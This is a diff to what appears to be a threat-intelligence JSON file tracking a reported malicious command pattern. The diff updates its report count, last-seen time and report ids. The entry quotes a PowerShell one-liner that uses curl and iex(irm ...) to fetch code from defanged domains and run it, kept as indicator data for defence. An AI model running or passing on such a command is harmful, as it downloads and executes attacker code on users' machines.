@@ -359,9 +359,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 7,
+    "ReportCount": 8,
     "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-07T15:37:43.650000+00:00",
+    "LastSeen": "2026-12-07T17:18:46.067000+00:00",
     "ReportIds": [
       "cmx5luhdq09vn0omlx41u0p3g",
       "cmx5vvpw10a7s0omlyu7z2j38",
@@ -369,7 +369,8 @@
       "cmx699vbc0ay90oml3g7qsnck",
       "cmx6a80qj0be40omluvbnozja",
       "cmx6pybg80da70omlovefww27",
-      "cmxdfpc5500f00omlsbmkz1wt"
+      "cmxdfpc5500f00omlsbmkz1wt",
+      "cmxdjb9xt01at0omler3ssuqe"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
